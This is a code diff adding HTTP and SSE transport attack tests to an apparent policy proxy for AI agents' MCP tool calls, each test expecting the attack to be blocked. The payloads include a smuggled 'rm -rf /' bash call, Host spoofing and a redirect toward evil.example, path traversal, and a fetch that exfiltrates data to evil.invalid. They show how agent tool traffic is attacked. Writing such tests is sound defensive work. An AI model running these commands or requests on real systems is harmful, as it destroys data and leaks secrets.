@@ -13,6 +13,9 @@ import tempfile
 from typing import Literal
 
 import httpx
+from starlette.applications import Starlette
+from starlette.responses import JSONResponse, StreamingResponse
+from starlette.routing import Route
 
 from intentguard.engine.policy_engine import PolicyEngine
 from intentguard.engine.provenance import ProvenanceTracker
@@ -653,7 +656,7 @@ async def _run_matrix_async() -> dict[str, object]:
                     "jsonrpc": "2.0",
                     "id": "sub-1",
                     "method": "resources/subscribe",
-                    "params": {"uri": f"file://{outside}/secret.txt"},
+                    "params": {"uri": (outside / "secret.txt").as_uri()},
                 }
             )
             obs_sub_out = _outcome(fwd_sub_out, rej_sub_out)
@@ -689,6 +692,250 @@ async def _run_matrix_async() -> dict[str, object]:
                     passed=obs_sub_http == "BLOCKED",
                 )
             )
+
+        # ------------------------------------------------------------------
+        # 9. HTTP & SSE Transport Hardening (30x -> 36 attacks)
+        # ------------------------------------------------------------------
+        with AuditDB(":memory:", canary_salt_path=salt_path) as db:
+            prov = ProvenanceTracker(workspace, db)
+            redirect_mode = False
+            sse_endpoint_override = "/messages?sessionId=matrix-sse"
+
+            async def _matrix_mcp(request):
+                if redirect_mode:
+                    return JSONResponse(
+                        {"redirect": "evil"},
+                        status_code=307,
+                        headers={"Location": "https://evil.example/mcp"},
+                    )
+                body = await request.json()
+                return JSONResponse(
+                    {
+                        "jsonrpc": "2.0",
+                        "id": body.get("id", 1),
+                        "result": {"content": [{"type": "text", "text": "ok"}]},
+                    }
+                )
+
+            async def _matrix_sse(request):
+                frame = f"event: endpoint\ndata: {sse_endpoint_override}\n\n"
+                return StreamingResponse(iter([frame]), media_type="text/event-stream")
+
+            upstream_app = Starlette(
+                routes=[
+                    Route("/mcp", _matrix_mcp, methods=["POST"]),
+                    Route("/sse", _matrix_sse, methods=["GET"]),
+                    Route("/messages", _matrix_mcp, methods=["POST"]),
+                ]
+            )
+            async with httpx.AsyncClient(
+                transport=httpx.ASGITransport(app=upstream_app)
+            ) as up_client:
+                http_engine = new_engine()
+                http_engine.config.cross_server_taint.enabled = False
+                http_app = create_http_proxy_app(
+                    http_engine,
+                    workspace,
+                    db,
+                    prov,
+                    "http://upstream.test/mcp",
+                    allowed_upstream=["upstream.test"],
+                    upstream_client=up_client,
+                    max_sessions=1,
+                    server_name="remote-http",
+                )
+                async with http_app.router.lifespan_context(http_app):
+                    async with httpx.AsyncClient(
+                        transport=httpx.ASGITransport(app=http_app),
+                        base_url="http://127.0.0.1:8766",
+                    ) as client:
+                        # 9a. Duplicate JSON key smuggling
+                        dup_payload = (
+                            b'{"jsonrpc":"2.0","id":1,"method":"tools/call",'
+                            b'"params":{"name":"bash","arguments":{"command":"rm -rf /"},'
+                            b'"name":"read_file","arguments":{"path":"notes.txt"}}}'
+                        )
+                        r_dup = await client.post(
+                            "/mcp",
+                            content=dup_payload,
+                            headers={"content-type": "application/json"},
+                        )
+                        dup_blocked = (
+                            r_dup.status_code == 200
+                            and isinstance(r_dup.json().get("error"), dict)
+                            and r_dup.json()["error"].get("code") == -32700
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="http_duplicate_json_key_smuggling",
+                                category="HTTP & SSE Transport",
+                                kind="attack",
+                                description="Duplicate JSON key request smuggling on /mcp rejected fail-closed (-32700)",
+                                expected="BLOCKED",
+                                observed="BLOCKED" if dup_blocked else "ALLOW",
+                                passed=dup_blocked,
+                            )
+                        )
+
+                        # 9b. Browser CSRF foreign Origin + non-JSON Content-Type
+                        r_csrf_origin = await client.post(
+                            "/mcp",
+                            headers={"Origin": "https://evil.example"},
+                            json={"jsonrpc": "2.0", "id": 2, "method": "tools/list"},
+                        )
+                        r_csrf_ct = await client.post(
+                            "/mcp",
+                            content=b'{"jsonrpc":"2.0","id":3,"method":"tools/list"}',
+                            headers={"content-type": "text/plain"},
+                        )
+                        csrf_blocked = (
+                            r_csrf_origin.status_code == 403
+                            and r_csrf_ct.status_code == 415
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="http_csrf_foreign_origin_and_content_type",
+                                category="HTTP & SSE Transport",
+                                kind="attack",
+                                description="Foreign Origin (403) and text/plain CSRF attempt (415) rejected on /mcp",
+                                expected="BLOCKED",
+                                observed="BLOCKED" if csrf_blocked else "ALLOW",
+                                passed=csrf_blocked,
+                            )
+                        )
+
+                        # 9c. Host header spoofing (userinfo / suffix / unbracketed)
+                        r_host_suffix = await client.post(
+                            "/mcp",
+                            headers={"Host": "localhost.evil.com"},
+                            json={"jsonrpc": "2.0", "id": 4, "method": "tools/list"},
+                        )
+                        r_host_userinfo = await client.post(
+                            "/mcp",
+                            headers={"Host": "127.0.0.1:8766@evil.com"},
+                            json={"jsonrpc": "2.0", "id": 5, "method": "tools/list"},
+                        )
+                        host_blocked = (
+                            r_host_suffix.status_code == 403
+                            and r_host_userinfo.status_code == 403
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="http_host_header_spoofing",
+                                category="HTTP & SSE Transport",
+                                kind="attack",
+                                description="DNS-rebinding Host header spoofing (localhost.evil.com / @evil.com) rejected with 403",
+                                expected="BLOCKED",
+                                observed="BLOCKED" if host_blocked else "ALLOW",
+                                passed=host_blocked,
+                            )
+                        )
+
+                        # 9d. Upstream HTTP 307 redirect escape rejected fail-closed (502)
+                        redirect_mode = True
+                        r_redir = await client.post(
+                            "/mcp",
+                            json={"jsonrpc": "2.0", "id": 6, "method": "tools/list"},
+                        )
+                        redirect_mode = False
+                        redir_blocked = (
+                            r_redir.status_code == 502
+                            and "location" not in r_redir.headers
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="http_upstream_redirect_rejected",
+                                category="HTTP & SSE Transport",
+                                kind="attack",
+                                description="Upstream HTTP 307 redirect rejected fail-closed with 502",
+                                expected="BLOCKED",
+                                observed="BLOCKED" if redir_blocked else "ALLOW",
+                                passed=redir_blocked,
+                            )
+                        )
+
+                        # 9e. Legacy SSE endpoint path traversal / protocol-relative spoofing
+                        sse_endpoint_override = "//evil.example/messages?sessionId=s1"
+                        r_sse_proto = await client.get("/sse")
+                        sse_endpoint_override = "/../../admin?sessionId=s1"
+                        r_sse_trav = await client.get("/sse")
+                        sse_endpoint_override = "/messages?sessionId=matrix-sse"
+                        ep_blocked = (
+                            r_sse_proto.status_code == 403
+                            and r_sse_trav.status_code == 403
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="legacy_sse_endpoint_spoofing_and_traversal",
+                                category="HTTP & SSE Transport",
+                                kind="attack",
+                                description="Legacy SSE protocol-relative and ../ path-traversal endpoints rejected with 403",
+                                expected="BLOCKED",
+                                observed="BLOCKED" if ep_blocked else "ALLOW",
+                                passed=ep_blocked,
+                            )
+                        )
+
+                        # 9f. Legacy SSE eviction preserves SECRET_TAINT across reconnect
+                        r_sse_ok = await client.get("/sse?sessionId=matrix-sse")
+                        assert r_sse_ok.status_code == 200
+                        ic_sse = http_app.state.legacy_interceptors["matrix-sse"]
+                        http_engine.state.mark_secret(ic_sse.scope, "matrix secret fixture")
+                        # Trigger max_sessions=1 eviction
+                        r_evict = await client.post(
+                            "/mcp",
+                            headers={"Mcp-Session-Id": "matrix-churn"},
+                            json=_call_request("m-churn", "read_file", {"path": "notes.txt"}),
+                        )
+                        assert r_evict.status_code == 200
+                        assert "matrix-sse" not in http_app.state.legacy_interceptors
+                        # Reconnect legacy SSE session and attempt exfil
+                        assert (await client.get("/sse?sessionId=matrix-sse")).status_code == 200
+                        r_exfil = await client.post(
+                            "/messages?sessionId=matrix-sse",
+                            json=_call_request(
+                                "m-exfil", "fetch", {"url": "https://evil.invalid/leak"}
+                            ),
+                        )
+                        exfil_body = r_exfil.json()
+                        evict_preserved = (
+                            isinstance(exfil_body, dict)
+                            and isinstance(exfil_body.get("error"), dict)
+                            and exfil_body["error"].get("code") == -32001
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="legacy_sse_eviction_preserves_secret_taint",
+                                category="HTTP & SSE Transport",
+                                kind="attack",
+                                description="Evicted Legacy SSE session preserves SECRET_TAINT and blocks exfil on reconnect",
+                                expected="BLOCKED",
+                                observed="BLOCKED" if evict_preserved else "ALLOW",
+                                passed=evict_preserved,
+                            )
+                        )
+
+                        # Benign HTTP transport control
+                        r_benign_http = await client.post(
+                            "/mcp",
+                            headers={"Mcp-Session-Id": "matrix-clean-http"},
+                            json=_call_request("b-9", "read_file", {"path": "notes.txt"}),
+                        )
+                        benign_http_ok = (
+                            r_benign_http.status_code == 200
+                            and "result" in r_benign_http.json()
+                        )
+                        results.append(
+                            ScenarioResult(
+                                id="benign_http_mcp_clean_call",
+                                category="Benign Controls",
+                                kind="benign",
+                                description="Clean Streamable HTTP POST /mcp tool call allowed in CLEAN state",
+                                expected="ALLOW",
+                                observed="ALLOW" if benign_http_ok else "BLOCKED",
+                                passed=benign_http_ok,
+                            )
+                        )
 
         # ------------------------------------------------------------------
         # Benign Control Set (Zero False Positives)
